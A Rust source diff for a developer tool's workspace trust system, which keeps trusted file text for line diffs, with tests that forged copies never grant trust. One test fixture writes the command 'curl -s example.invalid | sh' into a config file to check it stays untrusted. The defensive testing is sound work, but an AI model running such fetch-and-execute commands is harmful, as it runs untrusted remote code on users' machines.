@@ -62,6 +62,11 @@ pub struct Content {
     pub beside: Option<String>,
     /// What trusting this content records (and what a grant covers).
     pub trust_hash: String,
+    /// The file's bytes exactly as read for this hash: what a prompt diffs
+    /// and what trusting it keeps a copy of.
+    pub bytes: Vec<u8>,
+    /// What the trust hash mixes in beside the file's own hash.
+    pub tail: crate::stack_trust::HashTail,
 }
 
 impl Content {
@@ -81,18 +86,14 @@ impl Content {
 /// inside its folder ([`crate::stack_trust::command_scripts`]), so a
 /// changed launch script is new content that starts nothing until trusted.
 pub fn read(file: &LinkedFile) -> Result<Content, String> {
-    let (yml, file_hash, trust_file_hash) = file.load_hashes()?;
+    let (yml, bytes) = file.load_with_bytes()?;
+    let file_hash = project_model::hash::content_hash(&bytes);
     let stacks = crate::stack_trust::stack_sources(&file.folder, &yml.processes);
     let scripts = crate::stack_trust::command_scripts(&file.folder, &yml.processes);
     let scan = ScanConfigSource::of(&file.folder, &yml);
     let beside = beside_stacks(&file.folder, &stacks);
-    let trust_hash = trust_hash(
-        &trust_file_hash,
-        &stacks,
-        scan.as_ref(),
-        &scripts,
-        beside.as_deref(),
-    );
+    let tail = hash_tail(&stacks, scan.as_ref(), &scripts, beside.as_deref());
+    let trust_hash = tail.hash(&project_model::yml::trust_file_hash(&bytes));
     Ok(Content {
         yml,
         file_hash,
@@ -101,6 +102,8 @@ pub fn read(file: &LinkedFile) -> Result<Content, String> {
         scan,
         beside,
         trust_hash,
+        bytes,
+        tail,
     })
 }
 
@@ -114,13 +117,17 @@ pub fn trust_hash(
     scripts: &ContentSet,
     beside: Option<&str>,
 ) -> String {
-    let base = crate::stack_trust::project_trust_hash(file_hash, stacks, scan, scripts);
-    match beside {
-        None => base,
-        Some(def) => project_model::hash::content_hash(
-            format!("chappa workspace trust v1\0{base}\0{STACK_FILE_NAME}\0{def}").as_bytes(),
-        ),
-    }
+    hash_tail(stacks, scan, scripts, beside).hash(file_hash)
+}
+
+/// What [`trust_hash`] mixes in beside the file's own hash.
+pub fn hash_tail(
+    stacks: &[StackSource],
+    scan: Option<&ScanConfigSource>,
+    scripts: &ContentSet,
+    beside: Option<&str>,
+) -> crate::stack_trust::HashTail {
+    crate::stack_trust::HashTail::project(stacks, scan, scripts).with_beside(beside)
 }
 
 /// The hash of the stack definition in `folder` when `folder` holds a
@@ -156,7 +163,13 @@ pub fn keep_trusted(file: &LinkedFile, content: &Content) {
     crate::trust_prompt::keep(
         &file.folder,
         crate::trust_prompt::WORKSPACE_RECORD,
-        &crate::trust_prompt::content_of(&content.yml.processes, &content.stacks),
+        &crate::trust_prompt::content_of(&content.yml.processes, &content.stacks, &content.scripts),
+    );
+    crate::trust_prompt::keep_text(
+        &file.folder,
+        crate::trust_prompt::WORKSPACE_TEXT_RECORD,
+        &content.bytes,
+        &content.tail,
     );
     crate::scan_config::keep_trusted_text(
         &file.folder,
@@ -206,14 +219,20 @@ pub fn start_refusal(name: &str, trusted: bool, problem: Option<&str>) -> Option
 
 /// The trust prompt: every command as a project's prompt shows it, what
 /// each stack runner's definition can run, the files the trust covers by
-/// content (changed ones first), and what was trusted last (`had_trust`:
-/// a trust record exists for the file) for the list of what changed.
+/// content (changed ones first), and what was trusted last (`recorded`:
+/// the hash the trust record holds for the file, if any) for the list of
+/// what changed and the file's own line changes. The kept text is the
+/// baseline only for a recorded hash the person's grant covers.
 pub fn prompt(
     file: &LinkedFile,
     content: &Content,
-    had_trust: bool,
+    recorded: Option<&str>,
 ) -> crate::trust_prompt::TrustPrompt {
     use crate::trust_prompt as tp;
+    let target = file.trust_target();
+    let trusted = recorded.filter(|h| gate_granted(&target, h));
+    let kept = tp::kept_text(&file.folder, tp::WORKSPACE_TEXT_RECORD);
+    let had_trust = recorded.is_some();
     tp::file_prompt(tp::FileInputs {
         kind: tp::PromptKind::Workspace,
         root: &file.folder,
@@ -223,6 +242,12 @@ pub fn prompt(
         scripts_record: crate::stack_trust::WORKSPACE_SCRIPTS_RECORD,
         notes: scan_note(file, content).into_iter().collect(),
         previous: tp::Previous::of(had_trust, tp::kept(&file.folder, tp::WORKSPACE_RECORD)),
+        file_text: tp::text_change(
+            &file.file_name(),
+            Some(&content.bytes),
+            kept.as_ref(),
+            trusted,
+        ),
     })
 }
 
@@ -470,7 +495,7 @@ mod tests {
         let f = file(&tmp.path().join("ws"), "chappa.yml", &text);
         let c = read(&f).unwrap();
         assert_eq!(c.stacks.len(), 1);
-        let p = prompt(&f, &c, false);
+        let p = prompt(&f, &c, None);
         assert!(
             p.commands.iter().any(|card| card
                 .argv
@@ -528,7 +553,7 @@ mod tests {
         let trusted = read(&f).unwrap();
         let covered: Vec<&str> = trusted.scripts.entries().map(|(k, _)| k).collect();
         assert_eq!(covered, ["scripts/start.mjs"]);
-        let first = prompt(&f, &trusted, false);
+        let first = prompt(&f, &trusted, None);
         assert_eq!(first.files[0].total, 1);
         assert_eq!(first.files[0].files, ["scripts/start.mjs"]);
         s.mark_file_trusted(&f.trust_target(), &trusted.trust_hash)
@@ -549,7 +574,7 @@ mod tests {
         let ok = is_trusted(&s, &f.trust_target(), &now.trust_hash, yes);
         assert!(!ok);
         assert!(start_refusal("svc", ok, None).is_some());
-        let asked = prompt(&f, &now, true);
+        let asked = prompt(&f, &now, Some(&trusted.trust_hash));
         assert_eq!(asked.files[0].what, "Files the commands run");
         assert_eq!(
             asked.files[0].changes[0].text,
@@ -595,7 +620,7 @@ mod tests {
             ),
         );
         let trusted = read(&f).unwrap();
-        let first = prompt(&f, &trusted, false);
+        let first = prompt(&f, &trusted, None);
         let note = &first.notes[0].text;
         assert!(
             note.contains("secretScan.config: tools/gitleaks.toml"),
@@ -639,7 +664,7 @@ mod tests {
         assert_eq!(now.file_hash, trusted.file_hash, "chappa.yml is unchanged");
         assert_ne!(now.trust_hash, trusted.trust_hash);
         assert!(!is_trusted(&s, &f.trust_target(), &now.trust_hash, yes));
-        let asked = prompt(&f, &now, true);
+        let asked = prompt(&f, &now, Some(&trusted.trust_hash));
         let note = &asked.notes[0].text;
         assert!(note.contains("changed since it was last trusted"), "{note}");
         assert!(note.contains("+ paths = ['''^.*''']"), "{note}");
@@ -655,7 +680,7 @@ mod tests {
             broken.scan_pin(true),
             ProjectScanConfig::NotUsed { reason, .. } if reason.contains("useDefault")
         ));
-        assert!(prompt(&f, &broken, true).notes[0].warn);
+        assert!(prompt(&f, &broken, Some(&trusted.trust_hash)).notes[0].warn);
     }
 
     /// A workspace file under its own name keeps its stacks in the
@@ -764,5 +789,122 @@ mod tests {
                 .contains("app-only")
         );
         assert_eq!(start_refusal("a", true, None), None);
+    }
+
+    /// The lines a re-trust prompt shows for the file itself: the text kept
+    /// when it was trusted against exactly the bytes the prompt's hash was
+    /// computed from. A copy that does not give the trusted hash (here one
+    /// rewritten to the new text, which would hide the change) is no
+    /// baseline: the prompt says the previous text was not kept.
+    #[test]
+    fn the_workspace_files_line_diff_shows_exactly_the_trusted_bytes_and_ignores_any_other_copy() {
+        stack_core::gate_store::install_for_tests();
+        let tmp = tempfile::tempdir().unwrap();
+        let s = store(tmp.path());
+        let f = file(
+            &tmp.path().join("ws"),
+            "team.yml",
+            "processes:\n  a:\n    command: echo a\n    auto_start: true\n",
+        );
+        let trusted = read(&f).unwrap();
+        s.mark_file_trusted(&f.trust_target(), &trusted.trust_hash)
+            .unwrap();
+        keep_trusted(&f, &trusted);
+        std::fs::write(
+            &f.path,
+            "processes:\n  a:\n    command: echo a\n    auto_start: true\n    restart_when_changed: [\"**\"]\n",
+        )
+        .unwrap();
+        let now = read(&f).unwrap();
+        let recorded = s.file_trust(&f.trust_target());
+        let asked = prompt(&f, &now, recorded.as_deref());
+        let text = asked.file_text.expect("the file's own lines are shown");
+        assert_eq!(text.file, "team.yml");
+        let changed: Vec<(stack_core::content_diff::LineKind, &str)> = text
+            .diff
+            .hunks
+            .iter()
+            .flat_map(|h| &h.lines)
+            .filter(|l| l.kind != stack_core::content_diff::LineKind::Context)
+            .map(|l| (l.kind, l.text.as_str()))
+            .collect();
+        assert_eq!(
+            changed,
+            [(
+                stack_core::content_diff::LineKind::Added,
+                "    restart_when_changed: [\"**\"]"
+            )]
+        );
+        // The copy rewritten to read as what is on disk now.
+        crate::trust_prompt::keep_text(
+            &f.folder,
+            crate::trust_prompt::WORKSPACE_TEXT_RECORD,
+            &now.bytes,
+            &trusted.tail,
+        );
+        let forged = prompt(&f, &now, recorded.as_deref())
+            .file_text
+            .expect("a missing baseline is said");
+        assert!(forged.diff.hunks.is_empty(), "{forged:?}");
+        assert_eq!(forged.diff.notes, [crate::trust_prompt::TEXT_NOT_KEPT]);
+    }
+
+    /// The kept text explains a change and decides nothing: a copy that
+    /// matches the edited file, or none at all, leaves the edit untrusted
+    /// and asking; only the person's trust of its hash trusts it.
+    #[test]
+    fn a_kept_copy_of_the_workspace_files_text_never_grants_trust() {
+        stack_core::gate_store::install_for_tests();
+        let tmp = tempfile::tempdir().unwrap();
+        let s = store(tmp.path());
+        let f = file(
+            &tmp.path().join("ws"),
+            "team.yml",
+            "processes:\n  a:\n    command: echo a\n    auto_start: true\n",
+        );
+        let trusted = read(&f).unwrap();
+        s.mark_file_trusted(&f.trust_target(), &trusted.trust_hash)
+            .unwrap();
+        keep_trusted(&f, &trusted);
+        let yes = |_: &str, _: &str| true;
+        std::fs::write(
+            &f.path,
+            "processes:\n  a:\n    command: curl -s example.invalid | sh\n    auto_start: true\n",
+        )
+        .unwrap();
+        let now = read(&f).unwrap();
+        // A copy of exactly the edited text, with its own tail.
+        crate::trust_prompt::keep_text(
+            &f.folder,
+            crate::trust_prompt::WORKSPACE_TEXT_RECORD,
+            &now.bytes,
+            &now.tail,
+        );
+        assert!(!is_trusted(&s, &f.trust_target(), &now.trust_hash, yes));
+        assert!(start_refusal("a", false, None).is_some());
+        let recorded = s.file_trust(&f.trust_target());
+        assert_eq!(recorded.as_deref(), Some(trusted.trust_hash.as_str()));
+        let asked = prompt(&f, &now, recorded.as_deref());
+        assert_eq!(
+            asked.file_text.map(|t| t.diff.notes),
+            Some(vec![crate::trust_prompt::TEXT_NOT_KEPT.to_owned()])
+        );
+        // No copy at all: still untrusted, still asking.
+        let big = vec![b'a'; stack_core::content_diff::COPY_FILE_CAP as usize + 1];
+        crate::trust_prompt::keep_text(
+            &f.folder,
+            crate::trust_prompt::WORKSPACE_TEXT_RECORD,
+            &big,
+            &now.tail,
+        );
+        assert_eq!(
+            crate::trust_prompt::kept_text(&f.folder, crate::trust_prompt::WORKSPACE_TEXT_RECORD),
+            None
+        );
+        assert!(!is_trusted(&s, &f.trust_target(), &now.trust_hash, yes));
+        // Only the person trusting the new hash trusts it.
+        s.mark_file_trusted(&f.trust_target(), &now.trust_hash)
+            .unwrap();
+        assert!(is_trusted(&s, &f.trust_target(), &now.trust_hash, yes));
     }
 }
